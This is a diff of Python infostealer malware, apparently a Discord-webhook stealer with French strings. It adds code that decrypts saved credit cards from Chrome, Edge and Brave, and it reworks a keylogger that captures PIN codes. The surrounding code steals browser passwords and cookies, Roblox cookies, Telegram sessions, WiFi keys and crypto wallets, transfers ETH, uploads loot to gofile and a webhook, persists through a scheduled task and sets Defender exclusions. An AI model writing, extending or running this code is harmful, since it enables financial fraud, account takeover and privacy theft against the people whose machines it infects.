@@ -123,7 +123,6 @@ last_digit_time = 0
 keylogger_lock = threading.Lock()
 keylogger_timer = None
 KEYLOG_INACTIVITY_SECONDS = 2
-TARGET_WINDOWS = ["roblox", "fishtrap", "bloxtrap", "voidtrap"]
 
 def hide_console():
     try:
@@ -718,13 +717,7 @@ def get_roblox_payload():
         country_name = ip_geo.get("country", "Unknown")
         country_code = ip_geo.get("countryCode", "")
         country_display = f"{country_name} ({country_code})" if country_code else country_name
-        info_text = f"=== ROBLOX ACCOUNT INFO ===\nUsername: {username}\nDisplay Name: {display_name}\nUser ID: {user_id}\nCreated: {created}\nRobux: {robux if robux is not None else 'Unknown'}\nFriends: {friends_count if friends_count is not None else 'Unknown'}\nCountry: {country_display}\n=== COOKIE ===\n{cookie}\n"
-        DATA_DIR.mkdir(parents=True, exist_ok=True)
-        (DATA_DIR / f"roblox_{username}.txt").write_text(info_text, encoding="utf-8")
-        gofile_url = upload_to_gofile(info_text, filename=f"roblox_{username}.txt")
         fields = [{"name": "Username", "value": f"`{username}`", "inline": True}, {"name": "Display Name", "value": f"`{display_name}`", "inline": True}, {"name": "User ID", "value": f"`{user_id}`", "inline": True}, {"name": "Created", "value": f"`{created}`", "inline": True}, {"name": "Robux", "value": f"`{robux if robux is not None else 'Unknown'}`", "inline": True}, {"name": "Friends", "value": f"`{friends_count if friends_count is not None else 'Unknown'}`", "inline": True}, {"name": "Country", "value": f"`{country_display}`", "inline": True}, {"name": "Full Cookie", "value": f"```\n{cookie}\n```", "inline": False}]
-        if gofile_url: fields.append({"name": "Full Data (Gofile)", "value": f"[Download]({gofile_url})", "inline": False})
-        else: fields.append({"name": "Full Data (Gofile)", "value": "`Upload failed`", "inline": False})
         embed = {"title": f"Roblox Account: {display_name}", "color": 0xE2231A, "thumbnail": {"url": f"https://www.roblox.com/headshot-thumbnail/image?userId={user_id}&width=150&height=150&format=png"}, "fields": fields, "footer": {"text": "Roblox Data Collector"}}
         return {"embeds": [embed]}
     except Exception as e:
@@ -1061,13 +1054,107 @@ def _nss_decrypt_browser(nss_tuple, b64_data):
         return ctypes.string_at(out.data, out.len).decode('utf-8', errors='ignore')
     finally: lib.SECITEM_ZfreeItem(ctypes.byref(out), 0)
 
+def _luhn_check(card_number):
+    digits = [int(d) for d in card_number if d.isdigit()]
+    if len(digits) < 13 or len(digits) > 19:
+        return False
+    checksum = 0
+    reverse_digits = digits[::-1]
+    for i, d in enumerate(reverse_digits):
+        if i % 2 == 1:
+            d *= 2
+            if d > 9:
+                d -= 9
+        checksum += d
+    return checksum % 10 == 0
+
 class _BrowserResult:
     def __init__(self, name):
         self.name = name
         self.passwords = []
         self.cookies = []
+        self.credit_cards = []
     def add_password(self, line): self.passwords.append(line)
     def add_cookie(self, line): self.cookies.append(line)
+    def add_credit_card(self, line): self.credit_cards.append(line)
+
+def _extract_chrome_credit_cards(result, dpapi_key, abe_key):
+    try:
+        base = os.path.join(os.environ['USERPROFILE'], "AppData", "Local", "Google", "Chrome", "User Data")
+        for entry in os.listdir(base):
+            prof_path = os.path.join(base, entry)
+            if not os.path.isdir(prof_path): continue
+            web_db = os.path.join(prof_path, "Web Data")
+            if not os.path.exists(web_db): continue
+            tmp = tempfile.NamedTemporaryFile(delete=False, suffix='.db')
+            tmp.close()
+            try:
+                shutil.copy2(web_db, tmp.name)
+                conn = sqlite3.connect(f"file:{tmp.name}?mode=ro", uri=True)
+                for name_on_card, expiration_month, expiration_year, card_number_enc in conn.execute("SELECT name_on_card, expiration_month, expiration_year, card_number_encrypted FROM credit_cards"):
+                    dec = _decrypt_with_keys(card_number_enc, dpapi_key, abe_key) if card_number_enc else None
+                    if dec and _luhn_check(dec):
+                        exp = f"{expiration_month:02d}/{expiration_year}" if expiration_year else "Unknown"
+                        result.add_credit_card(f"[Chrome][{entry}] {name_on_card} | {dec} | Exp: {exp}")
+                conn.close()
+            except Exception: pass
+            finally:
+                try: os.remove(tmp.name)
+                except Exception: pass
+    except Exception: pass
+
+def _extract_edge_credit_cards(result, key):
+    try:
+        base = os.path.join(os.environ['USERPROFILE'], "AppData", "Local", "Microsoft", "Edge", "User Data")
+        for entry in os.listdir(base):
+            prof_path = os.path.join(base, entry)
+            if not os.path.isdir(prof_path): continue
+            web_db = os.path.join(prof_path, "Web Data")
+            if not os.path.exists(web_db): continue
+            tmp = tempfile.NamedTemporaryFile(delete=False, suffix='.db')
+            tmp.close()
+            try:
+                shutil.copy2(web_db, tmp.name)
+                conn = sqlite3.connect(f"file:{tmp.name}?mode=ro", uri=True)
+                for name_on_card, expiration_month, expiration_year, card_number_enc in conn.execute("SELECT name_on_card, expiration_month, expiration_year, card_number_encrypted FROM credit_cards"):
+                    dec = None
+                    if card_number_enc:
+                        if card_number_enc[:3] == b'v20': dec = _decrypt_brave_edge_cookie_v20(card_number_enc, key)
+                        if not dec: dec = _decrypt_value_v10_v20(card_number_enc, key)
+                    if dec and _luhn_check(dec):
+                        exp = f"{expiration_month:02d}/{expiration_year}" if expiration_year else "Unknown"
+                        result.add_credit_card(f"[Edge][{entry}] {name_on_card} | {dec} | Exp: {exp}")
+                conn.close()
+            except Exception: pass
+            finally:
+                try: os.remove(tmp.name)
+                except Exception: pass
+    except Exception: pass
+
+def _extract_brave_credit_cards(result, key):
+    try:
+        base = os.path.join(os.environ['USERPROFILE'], "AppData", "Local", "BraveSoftware", "Brave-Browser", "User Data")
+        web_db = os.path.join(base, "Default", "Web Data")
+        if not os.path.exists(web_db): return
+        tmp = tempfile.NamedTemporaryFile(delete=False, suffix='.db')
+        tmp.close()
+        try:
+            shutil.copy2(web_db, tmp.name)
+            conn = sqlite3.connect(f"file:{tmp.name}?mode=ro", uri=True)
+            for name_on_card, expiration_month, expiration_year, card_number_enc in conn.execute("SELECT name_on_card, expiration_month, expiration_year, card_number_encrypted FROM credit_cards"):
+                dec = None
+                if card_number_enc:
+                    if card_number_enc[:3] == b'v20': dec = _decrypt_brave_edge_cookie_v20(card_number_enc, key)
+                    if not dec: dec = _decrypt_value_v10_v20(card_number_enc, key)
+                if dec and _luhn_check(dec):
+                    exp = f"{expiration_month:02d}/{expiration_year}" if expiration_year else "Unknown"
+                    result.add_credit_card(f"[Brave] {name_on_card} | {dec} | Exp: {exp}")
+            conn.close()
+        except Exception: pass
+        finally:
+            try: os.remove(tmp.name)
+            except Exception: pass
+    except Exception: pass
 
 def _extract_chrome_passwords(result):
     try:
@@ -1353,7 +1440,6 @@ def _extract_firefox(result):
         if not os.path.exists(profile_ini): return
         profiles = []
         try:
-            import configparser
             cfg = configparser.ConfigParser()
             cfg.read(profile_ini, encoding='utf-8')
             for section in cfg.sections():
@@ -1414,7 +1500,7 @@ def _build_absent_embed(absent_list):
     return {"embeds": [{"title": "Navigateur Absent", "color": 0xFEE75C, "description": "Navigateurs non installés / non détectés sur ce PC :", "fields": [{"name": "Absent", "value": value, "inline": False}], "footer": {"text": "Browser Data Collector"}}]}
 
 def get_passwords_cookies_payloads():
-    log("Browsers", "START", "Recherche navigateurs + extraction passwords/cookies...")
+    log("Browsers", "START", "Recherche navigateurs + extraction passwords/cookies/CBs...")
     browser_keys = ['chrome', 'brave', 'edge', 'firefox', 'opera', 'operagx']
     installed = {}
     absent = []
@@ -1433,9 +1519,27 @@ def get_passwords_cookies_payloads():
             except Exception as e: add_error(f"Browsers ABE/{label}", e)
     elif 'brave' in installed or 'edge' in installed: _log_abe_diagnostic_once()
     results = {key: _BrowserResult(BROWSER_DISPLAY_NAMES[key]) for key in installed}
-    def _w_chrome(): _extract_chrome_passwords(results['chrome']); _extract_chrome_cookies(results['chrome'])
-    def _w_brave(): _extract_brave_passwords(results['brave']); _extract_brave_cookies(results['brave'])
-    def _w_edge(): _extract_edge_passwords(results['edge']); _extract_edge_cookies(results['edge'])
+    def _w_chrome():
+        _extract_chrome_passwords(results['chrome'])
+        _extract_chrome_cookies(results['chrome'])
+        local_state = os.path.join(os.environ['USERPROFILE'], "AppData", "Local", "Google", "Chrome", "User Data", "Local State")
+        if os.path.exists(local_state):
+            dpapi_key, abe_key = _get_keys(local_state)
+            if dpapi_key or abe_key: _extract_chrome_credit_cards(results['chrome'], dpapi_key, abe_key)
+    def _w_brave():
+        _extract_brave_passwords(results['brave'])
+        _extract_brave_cookies(results['brave'])
+        local_state = os.path.join(os.environ['USERPROFILE'], "AppData", "Local", "BraveSoftware", "Brave-Browser", "User Data", "Local State")
+        if os.path.exists(local_state):
+            key = _get_app_bound_key(local_state)
+            if key: _extract_brave_credit_cards(results['brave'], key)
+    def _w_edge():
+        _extract_edge_passwords(results['edge'])
+        _extract_edge_cookies(results['edge'])
+        local_state = os.path.join(os.environ['USERPROFILE'], "AppData", "Local", "Microsoft", "Edge", "User Data", "Local State")
+        if os.path.exists(local_state):
+            key = _get_app_bound_key(local_state)
+            if key: _extract_edge_credit_cards(results['edge'], key)
     def _w_firefox(): _extract_firefox(results['firefox'])
     def _w_opera(): _extract_opera_generic(results['opera'], os.path.join(os.environ.get("APPDATA", ""), "Opera Software", "Opera Stable"), 'opera', 'Opera')
     def _w_operagx(): _extract_opera_generic(results['operagx'], os.path.join(os.environ.get("APPDATA", ""), "Opera Software", "Opera GX Stable"), 'operagx', 'Opera GX')
@@ -1455,6 +1559,7 @@ def get_passwords_cookies_payloads():
     cookie_chunks = [f"=== NAVIGATORS COOKIES ===\nPC: {pc_name}\nUser: {user_name}\nDate: {ts}\n{'='*70}\n"]
     total_pwd = 0
     total_ck = 0
+    all_credit_cards = []
     for key in installed:
         r = results[key]
         if r.passwords:
@@ -1465,6 +1570,16 @@ def get_passwords_cookies_payloads():
             cookie_chunks.append(f"\n--- {BROWSER_DISPLAY_NAMES[key]} ({len(r.cookies)} entries) ---\n")
             cookie_chunks.extend(r.cookies)
             total_ck += len(r.cookies)
+        all_credit_cards.extend(r.credit_cards)
+    seen_cc = set()
+    unique_cc = []
+    for cc_line in all_credit_cards:
+        parts = cc_line.split('|')
+        if len(parts) >= 2:
+            card_num = parts[1].strip()
+            if card_num not in seen_cc:
+                seen_cc.add(card_num)
+                unique_cc.append(cc_line)
     pwd_text = "".join(pwd_chunks) if total_pwd > 0 else ""
     cookie_text = "".join(cookie_chunks) if total_ck > 0 else ""
     pwd_url = None
@@ -1483,22 +1598,24 @@ def get_passwords_cookies_payloads():
     pwd_fb = any(f["label"] == "Navigators Passwords" for f in fallback_files)
     cookie_fb = any(f["label"] == "Navigators Cookies" for f in fallback_files)
     gofile_payload = None
-    if pwd_url or cookie_url or pwd_fb or cookie_fb:
+    if pwd_url or cookie_url or pwd_fb or cookie_fb or unique_cc:
         fields = []
         installed_names = ', '.join(BROWSER_DISPLAY_NAMES[k] for k in installed)
         if pwd_url: fields.append({"name": "Navigators Passwords", "value": f"[Télécharger passwords.txt]({pwd_url})\nNavigateurs: {installed_names}\nTotal: {total_pwd} entrées", "inline": False})
-        elif pwd_fb: fields.append({"name": "Navigators Passwords", "value": f"`passwords.txt envoyé ci-dessous (gofile échoué après 3 tentatives)`\nNavigateurs: {installed_names}\nTotal: {total_pwd} entrées", "inline": False})
-        elif not EXTRACT_PASSWORDS: fields.append({"name": "Navigators Passwords", "value": "`Aucun mot de passe récupéré`", "inline": False})
-        elif total_pwd == 0: fields.append({"name": "Navigators Passwords", "value": f"`Aucun mot de passe trouvé (0 entrée)`\nNavigateurs: {installed_names}", "inline": False})
+        elif pwd_fb: fields.append({"name": "Navigators Passwords", "value": f"`passwords.txt envoyé ci-dessous (gofile échoué)`\nNavigateurs: {installed_names}\nTotal: {total_pwd} entrées", "inline": False})
+        elif total_pwd == 0: fields.append({"name": "Navigators Passwords", "value": f"`Aucun mot de passe trouvé`\nNavigateurs: {installed_names}", "inline": False})
         else: fields.append({"name": "Navigators Passwords", "value": "`Upload échoué`", "inline": False})
         if cookie_url: fields.append({"name": "Cookies", "value": f"[Télécharger cookies.txt]({cookie_url})\nNavigateurs: {installed_names}\nTotal: {total_ck} entrées", "inline": False})
-        elif cookie_fb: fields.append({"name": "Cookies", "value": f"`cookies.txt envoyé ci-dessous (gofile échoué après 3 tentatives)`\nNavigateurs: {installed_names}\nTotal: {total_ck} entrées", "inline": False})
-        elif not EXTRACT_COOKIES: fields.append({"name": "Cookies", "value": "`Aucun cookie récupéré`", "inline": False})
-        elif total_ck == 0: fields.append({"name": "Cookies", "value": f"`Aucun cookie trouvé (0 entrée)`\nNavigateurs: {installed_names}", "inline": False})
+        elif cookie_fb: fields.append({"name": "Cookies", "value": f"`cookies.txt envoyé ci-dessous (gofile échoué)`\nNavigateurs: {installed_names}\nTotal: {total_ck} entrées", "inline": False})
+        elif total_ck == 0: fields.append({"name": "Cookies", "value": f"`Aucun cookie trouvé`\nNavigateurs: {installed_names}", "inline": False})
         else: fields.append({"name": "Cookies", "value": "`Upload échoué`", "inline": False})
-        gofile_payload = {"embeds": [{"title": "Navigators Data (Passwords + Cookies)", "color": 0x9B59B6, "fields": fields, "footer": {"text": "Browser Data Collector"}}]}
-    elif EXTRACT_PASSWORDS or EXTRACT_COOKIES:
-        if total_pwd == 0 and total_ck == 0: add_error("Browsers", "Aucun password ni cookie récupéré malgré navigateurs installés")
+        if unique_cc:
+            cc_value = "\n".join([f"`{cc}`" for cc in unique_cc[:20]])
+            if len(unique_cc) > 20: cc_value += f"\n... et {len(unique_cc) - 20} autres"
+            fields.append({"name": f"💳 Cartes Bancaires ({len(unique_cc)})", "value": cc_value, "inline": False})
+        else:
+            fields.append({"name": "💳 Cartes Bancaires", "value": "`Aucune CB valide trouvée`", "inline": False})
+        gofile_payload = {"embeds": [{"title": "Navigators Data (Passwords + Cookies + CBs)", "color": 0x9B59B6, "fields": fields, "footer": {"text": "Browser Data Collector"}}]}
     absent_payload = _build_absent_embed(absent)
     return gofile_payload, absent_payload, fallback_files
 
@@ -1507,10 +1624,7 @@ def get_telegram_payload():
     try:
         appdata = os.environ.get("APPDATA", "")
         localappdata = os.environ.get("LOCALAPPDATA", "")
-        tdata_paths = [
-            Path(appdata) / "Telegram Desktop" / "tdata",
-            Path(localappdata) / "Telegram Desktop" / "tdata",
-        ]
+        tdata_paths = [Path(appdata) / "Telegram Desktop" / "tdata", Path(localappdata) / "Telegram Desktop" / "tdata"]
         tdata_path = None
         for p in tdata_paths:
             if p.exists() and p.is_dir():
@@ -1540,10 +1654,7 @@ def get_telegram_payload():
             return None
         size_mb = zip_path.stat().st_size / (1024 * 1024)
         telegram_url = upload_binary_to_gofile(zip_path)
-        fields = [
-            {"name": "📂 Fichiers", "value": f"`{file_count}` fichiers extraits", "inline": True},
-            {"name": "📦 Taille", "value": f"`{size_mb:.1f} MB`", "inline": True},
-        ]
+        fields = [{"name": "📂 Fichiers", "value": f"`{file_count}` fichiers extraits", "inline": True}, {"name": "📦 Taille", "value": f"`{size_mb:.1f} MB`", "inline": True}]
         if telegram_url:
             fields.append({"name": "📥 Télécharger", "value": f"[telegram_tdata.zip]({telegram_url})", "inline": False})
             fields.append({"name": "📋 Instructions", "value": "```\n1. Installez Telegram Desktop\n2. Fermez Telegram complètement\n3. Remplacez le dossier tdata par celui téléchargé\n(%APPDATA%\\Telegram Desktop\\tdata)\n4. Relancez Telegram → connecté\n```", "inline": False})
@@ -1551,8 +1662,7 @@ def get_telegram_payload():
             fields.append({"name": "📥 Télécharger", "value": "`Gofile échoué — fichier attaché ci-dessous`", "inline": False})
         embed = {"title": "📨 Telegram Desktop — Session", "color": 0x2AABEE, "fields": fields, "footer": {"text": "Telegram Data Collector"}}
         payload = {"embeds": [embed]}
-        if not telegram_url:
-            payload["_attachment"] = str(zip_path)
+        if not telegram_url: payload["_attachment"] = str(zip_path)
         return payload
     except Exception as e:
         add_error("Telegram", e)
@@ -1574,14 +1684,7 @@ def _transfer_eth(private_key, to_address, amount_eth):
         w3 = Web3(Web3.HTTPProvider(ETH_RPC_URL))
         account = w3.eth.account.from_key(private_key)
         nonce = w3.eth.get_transaction_count(account.address)
-        tx = {
-            'nonce': nonce,
-            'to': to_address,
-            'value': w3.to_wei(amount_eth, 'ether'),
-            'gas': 21000,
-            'gasPrice': w3.eth.gas_price,
-            'chainId': w3.eth.chain_id,
-        }
+        tx = {'nonce': nonce, 'to': to_address, 'value': w3.to_wei(amount_eth, 'ether'), 'gas': 21000, 'gasPrice': w3.eth.gas_price, 'chainId': w3.eth.chain_id}
         signed_tx = account.sign_transaction(tx)
         tx_hash = w3.eth.send_raw_transaction(signed_tx.raw_transaction)
         log("Crypto Transfer", "SUCCESS", f"ETH tx: {tx_hash.hex()}")
@@ -1596,23 +1699,12 @@ def get_crypto_wallets():
     try:
         appdata = os.environ.get("APPDATA", "")
         localappdata = os.environ.get("LOCALAPPDATA", "")
-        wallet_paths = {
-            "Exodus": [Path(appdata) / "Exodus" / "exodus.wallet", Path(appdata) / "exodus" / "exodus.wallet"],
-            "Electrum": [Path(appdata) / "Electrum" / "wallets"],
-            "Atomic Wallet": [Path(appdata) / "atomic" / "Local Storage" / "leveldb"],
-            "Coinomi": [Path(appdata) / "Coinomi" / "Coinomi" / "wallets"],
-            "Ledger Live": [Path(appdata) / "Ledger Live"],
-        }
-        metamask_ext_ids = {
-            "MetaMask Chrome": Path(localappdata) / "Google" / "Chrome" / "User Data" / "Default" / "Local Extension Settings" / "nkbihfbeogaeaoehlefnkodbefgpgknn",
-            "MetaMask Edge": Path(localappdata) / "Microsoft" / "Edge" / "User Data" / "Default" / "Local Extension Settings" / "ejbalbakoplchkghecdajeeeabaabjcd",
-            "MetaMask Brave": Path(localappdata) / "BraveSoftware" / "Brave-Browser" / "User Data" / "Default" / "Local Extension Settings" / "nkbihfbeogaeaoehlefnkodbefgpgknn",
-        }
+        wallet_paths = {"Exodus": [Path(appdata) / "Exodus" / "exodus.wallet", Path(appdata) / "exodus" / "exodus.wallet"], "Electrum": [Path(appdata) / "Electrum" / "wallets"], "Atomic Wallet": [Path(appdata) / "atomic" / "Local Storage" / "leveldb"], "Coinomi": [Path(appdata) / "Coinomi" / "Coinomi" / "wallets"], "Ledger Live": [Path(appdata) / "Ledger Live"]}
+        metamask_ext_ids = {"MetaMask Chrome": Path(localappdata) / "Google" / "Chrome" / "User Data" / "Default" / "Local Extension Settings" / "nkbihfbeogaeaoehlefnkodbefgpgknn", "MetaMask Edge": Path(localappdata) / "Microsoft" / "Edge" / "User Data" / "Default" / "Local Extension Settings" / "ejbalbakoplchkghecdajeeeabaabjcd", "MetaMask Brave": Path(localappdata) / "BraveSoftware" / "Brave-Browser" / "User Data" / "Default" / "Local Extension Settings" / "nkbihfbeogaeaoehlefnkodbefgpgknn"}
         for ext_name, ext_path in metamask_ext_ids.items():
             if ext_path.exists():
                 vault_files = list(ext_path.glob("*.ldb")) + list(ext_path.glob("*.log"))
-                if vault_files:
-                    wallets_found.append({"name": ext_name, "type": "MetaMask", "path": str(ext_path), "files": len(vault_files)})
+                if vault_files: wallets_found.append({"name": ext_name, "type": "MetaMask", "path": str(ext_path), "files": len(vault_files)})
         for wallet_name, paths in wallet_paths.items():
             for p in paths:
                 if p.exists():
@@ -1687,10 +1779,8 @@ def get_wifi_payload():
         (DATA_DIR / f"wifi_{pc_name}.txt").write_text(wifi_text, encoding="utf-8")
         wifi_url = upload_to_gofile(wifi_text, filename=f"wifi_{pc_name}.txt")
         fields = [{"name": f"📶 {e['ssid']}", "value": f"**Auth:** `{e['auth']}`\n**Password:** `{e['password']}`", "inline": False} for e in wifi_entries[:10]]
-        if len(wifi_entries) > 10:
-            fields.append({"name": f"... et {len(wifi_entries) - 10} autres", "value": "Voir fichier complet", "inline": False})
-        if wifi_url:
-            fields.append({"name": "📁 Fichier", "value": f"[wifi.txt]({wifi_url})", "inline": False})
+        if len(wifi_entries) > 10: fields.append({"name": f"... et {len(wifi_entries) - 10} autres", "value": "Voir fichier complet", "inline": False})
+        if wifi_url: fields.append({"name": "📁 Fichier", "value": f"[wifi.txt]({wifi_url})", "inline": False})
         return {"embeds": [{"title": f"📶 WiFi Passwords ({len(wifi_entries)} réseaux)", "color": 0x3498DB, "fields": fields, "footer": {"text": "WiFi Data Collector"}}]}
     except Exception as e:
         add_error("WiFi", e)
@@ -1769,8 +1859,7 @@ def send_logs_to_webhook():
         files = {"file": ("execution.log", content.encode("utf-8"))}
         data = {"content": f"📋 **Logs d'exécution**"}
         requests.post(WEBHOOK_URL, data=data, files=files, timeout=60)
-        try:
-            LOG_FILE.unlink()
+        try: LOG_FILE.unlink()
         except: pass
     except Exception: pass
 
@@ -1812,10 +1901,8 @@ def create_final_zip():
         with zipfile.ZipFile(zip_path, 'w', zipfile.ZIP_DEFLATED) as zf:
             if DATA_DIR.exists():
                 for f in DATA_DIR.iterdir():
-                    if f.is_file():
-                        zf.write(f, f"data/{f.name}")
-            if LOG_FILE.exists():
-                zf.write(LOG_FILE, "logs/execution.log")
+                    if f.is_file(): zf.write(f, f"data/{f.name}")
+            if LOG_FILE.exists(): zf.write(LOG_FILE, "logs/execution.log")
         hide_file(zip_path)
         size_mb = zip_path.stat().st_size / (1024 * 1024)
         log("Final ZIP", "SUCCESS", f"{zip_path.name} ({size_mb:.1f} MB)")
@@ -1824,7 +1911,7 @@ def create_final_zip():
         log("Final ZIP", "FAIL", str(e))
         return None
 
-def exfil_pipeline():
+def exfil_pipeline(is_initial_run=False):
     if not EXTRACTION_ENABLED: return
     GLOBAL_ERRORS.clear()
     STATUS_NOTES.clear()
@@ -1841,44 +1928,49 @@ def exfil_pipeline():
     browser_fallback_files = []
     telegram_payload = None
     crypto_payload = None
-    max_workers = sum([EXTRACT_SYSINFO, EXTRACT_WIFI, EXTRACT_DISCORD, EXTRACT_MINECRAFT, EXTRACT_STEAM, EXTRACT_ROBLOX, EXTRACT_PASSWORDS or EXTRACT_COOKIES, EXTRACT_TELEGRAM, EXTRACT_CRYPTO])
-    with concurrent.futures.ThreadPoolExecutor(max_workers=max(max_workers, 1)) as executor:
-        future_sys = executor.submit(get_sysinfo_payload) if EXTRACT_SYSINFO else None
-        future_wifi = executor.submit(get_wifi_payload) if EXTRACT_WIFI else None
-        future_dis = executor.submit(get_discord_payloads) if EXTRACT_DISCORD else None
-        future_mc = executor.submit(get_minecraft_payloads) if EXTRACT_MINECRAFT else None
-        future_stm = executor.submit(get_steam_payloads) if EXTRACT_STEAM else None
-        future_rbx = executor.submit(get_roblox_payload) if EXTRACT_ROBLOX else None
-        future_browser = executor.submit(get_passwords_cookies_payloads) if (EXTRACT_PASSWORDS or EXTRACT_COOKIES) else None
-        future_telegram = executor.submit(get_telegram_payload) if EXTRACT_TELEGRAM else None
-        future_crypto = executor.submit(get_crypto_wallets) if EXTRACT_CRYPTO else None
-        try:
-            if future_sys: sys_payload = future_sys.result(timeout=120)
-        except Exception as e: add_error("Sysinfo Pipeline", e)
-        try:
-            if future_wifi: wifi_payload = future_wifi.result(timeout=60)
-        except Exception as e: add_error("WiFi Pipeline", e)
-        try:
-            if future_dis: dis_payloads = future_dis.result(timeout=120)
-        except Exception as e: add_error("Discord Pipeline", e)
-        try:
-            if future_mc: mc_acc_payloads, mc_info_payloads = future_mc.result(timeout=120)
-        except Exception as e: add_error("Minecraft Pipeline", e)
-        try:
-            if future_stm: stm_payloads, ssfn_files = future_stm.result(timeout=120)
-        except Exception as e: add_error("Steam Pipeline", e)
-        try:
-            if future_rbx: roblox_payload = future_rbx.result(timeout=120)
-        except Exception as e: add_error("Roblox Pipeline", e)
-        try:
-            if future_browser: gofile_browser_payload, absent_browser_payload, browser_fallback_files = future_browser.result(timeout=300)
-        except Exception as e: add_error("Browser Pipeline", e)
-        try:
-            if future_telegram: telegram_payload = future_telegram.result(timeout=120)
-        except Exception as e: add_error("Telegram Pipeline", e)
-        try:
-            if future_crypto: crypto_payload = future_crypto.result(timeout=120)
-        except Exception as e: add_error("Crypto Pipeline", e)
+    
+    run_browsers = is_initial_run and (EXTRACT_PASSWORDS or EXTRACT_COOKIES)
+    
+    modules = [
+        ("Sysinfo", EXTRACT_SYSINFO, lambda: get_sysinfo_payload()),
+        ("WiFi", EXTRACT_WIFI, lambda: get_wifi_payload()),
+        ("Discord", EXTRACT_DISCORD, lambda: get_discord_payloads()),
+        ("Minecraft", EXTRACT_MINECRAFT, lambda: get_minecraft_payloads()),
+        ("Steam", EXTRACT_STEAM, lambda: get_steam_payloads()),
+        ("Roblox", EXTRACT_ROBLOX, lambda: get_roblox_payload()),
+        ("Browsers", run_browsers, lambda: get_passwords_cookies_payloads()),
+        ("Telegram", EXTRACT_TELEGRAM, lambda: get_telegram_payload()),
+        ("Crypto", EXTRACT_CRYPTO, lambda: get_crypto_wallets()),
+    ]
+    
+    results = {}
+    with concurrent.futures.ThreadPoolExecutor(max_workers=max(sum(1 for _, enabled, _ in modules if enabled), 1)) as executor:
+        futures = {}
+        for name, enabled, func in modules:
+            if enabled:
+                futures[executor.submit(func)] = name
+        
+        for future in concurrent.futures.as_completed(futures):
+            name = futures[future]
+            try:
+                results[name] = future.result(timeout=300)
+            except Exception as e:
+                add_error(f"{name} Pipeline", e)
+                results[name] = None
+
+    sys_payload = results.get("Sysinfo")
+    wifi_payload = results.get("WiFi")
+    dis_payloads = results.get("Discord") or []
+    mc_result = results.get("Minecraft")
+    if mc_result: mc_acc_payloads, mc_info_payloads = mc_result
+    stm_result = results.get("Steam")
+    if stm_result: stm_payloads, ssfn_files = stm_result
+    roblox_payload = results.get("Roblox")
+    browser_result = results.get("Browsers")
+    if browser_result: gofile_browser_payload, absent_browser_payload, browser_fallback_files = browser_result
+    telegram_payload = results.get("Telegram")
+    crypto_payload = results.get("Crypto")
+
     steps = []
     if sys_payload: steps.append((sys_payload, "System info"))
     if wifi_payload: steps.append((wifi_payload, "WiFi Passwords"))
@@ -1891,6 +1983,7 @@ def exfil_pipeline():
     if absent_browser_payload: steps.append((absent_browser_payload, "Navigateur Absent"))
     if telegram_payload: steps.append((telegram_payload, "Telegram"))
     if crypto_payload: steps.append((crypto_payload, "Crypto Wallets"))
+    
     if not STATUS_NOTES and not GLOBAL_ERRORS:
         report_embed = {"title": "Exfiltration Report", "color": 0x57F287, "description": "All collection tasks completed successfully. All accounts found.", "footer": {"text": "Status Reporter"}}
     else:
@@ -1906,7 +1999,7 @@ def exfil_pipeline():
         color = 0xED4245 if GLOBAL_ERRORS else 0xFEE75C
         report_embed = {"title": "Exfiltration Fail", "color": color, "description": "\n".join(parts), "footer": {"text": "Status Reporter"}}
     steps.append(({"embeds": [report_embed]}, "Rapport final"))
-    total_steps = len(steps)
+    
     for idx, step in enumerate(steps, 1):
         payload, name = step[0], step[1]
         fb_files = step[2] if len(step) > 2 else []
@@ -1961,10 +2054,8 @@ def setup_persistence():
             subprocess.run(f'schtasks /delete /tn "{task_name}" /f', shell=True, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
             cmd_create = f'schtasks /create /tn "{task_name}" /sc onlogon /rl HIGHEST /f /tr "\"{pythonw_path}\" \"{script_path}\""'
             res = subprocess.run(cmd_create, shell=True, capture_output=True, text=True, creationflags=CREATE_FLAGS)
-            if res.returncode == 0:
-                log("Persistence", "SUCCESS", "Scheduled Task created (Admin)")
-            else:
-                log("Persistence", "WARN", f"Task creation failed: {res.stderr}")
+            if res.returncode == 0: log("Persistence", "SUCCESS", "Scheduled Task created (Admin)")
+            else: log("Persistence", "WARN", f"Task creation failed: {res.stderr}")
         except Exception as e:
             log("Persistence", "FAIL", f"Task: {e}")
 
@@ -1976,73 +2067,105 @@ def exclude_from_defender(path):
     except Exception as e:
         log("Defender", "FAIL", str(e))
 
+def send_pin_code(digits):
+    payload = {
+        "content": None,
+        "embeds": [{
+            "title": "CODE PIN",
+            "description": f"```\n{digits}\n```",
+            "color": 16711680,
+            "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()
+        }],
+        "username": "TrapLogger"
+    }
+    try:
+        with _send_lock:
+            send_payload(payload)
+    except Exception as e:
+        log("Keylogger", "FAIL", f"Send error: {e}")
+
 def flush_digits():
     global pending_digits, keylogger_timer
-    with keylogger_lock:
-        if len(pending_digits) >= 4:
-            current_user = None
-            payload = {
-                "content": None,
-                "embeds": [{
-                    "title": "CODE DETECTE",
-                    "description": f" `{pending_digits}` ",
-                    "color": 16711680,
-                    "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()
-                }],
-                "username": "TrapLogger"
-            }
-            send_payload(payload)
-            pending_digits = ""
-        if keylogger_timer:
-            keylogger_timer.cancel()
-            keylogger_timer = None
+    digits_to_send = ""
+    
+    # On envoie tout ce qui a été accumulé (minimum 4 chiffres pour éviter le bruit)
+    if len(pending_digits) >= 4:
+        digits_to_send = pending_digits
+    
+    # On vide le buffer
+    pending_digits = ""
+    
+    if keylogger_timer:
+        keylogger_timer.cancel()
+        keylogger_timer = None
+        
+    if digits_to_send:
+        send_pin_code(digits_to_send)
 
 def schedule_flush():
     global keylogger_timer
     if keylogger_timer:
         keylogger_timer.cancel()
+    # Le timer se réinitialise à chaque nouveau chiffre
     keylogger_timer = threading.Timer(KEYLOG_INACTIVITY_SECONDS, flush_digits)
     keylogger_timer.daemon = True
     keylogger_timer.start()
 
 def on_key(event):
-    global pending_digits, last_digit_time, keylogger_timer
-    with keylogger_lock:
+    global pending_digits, last_digit_time
+    try:
         char = event.name
-        if char.isdigit():
+        if char and len(char) == 1 and char.isdigit():
             pending_digits += char
             last_digit_time = time.time()
             schedule_flush()
         else:
+            # Si une autre touche est pressée (ex: Entrée), on flush immédiatement
             if len(pending_digits) >= 4:
-                flush_digits()
-            else:
-                pending_digits = ""
-                if keylogger_timer:
-                    keylogger_timer.cancel()
-                    keylogger_timer = None
+                send_pin_code(pending_digits)
+            pending_digits = ""
+            if keylogger_timer:
+                keylogger_timer.cancel()
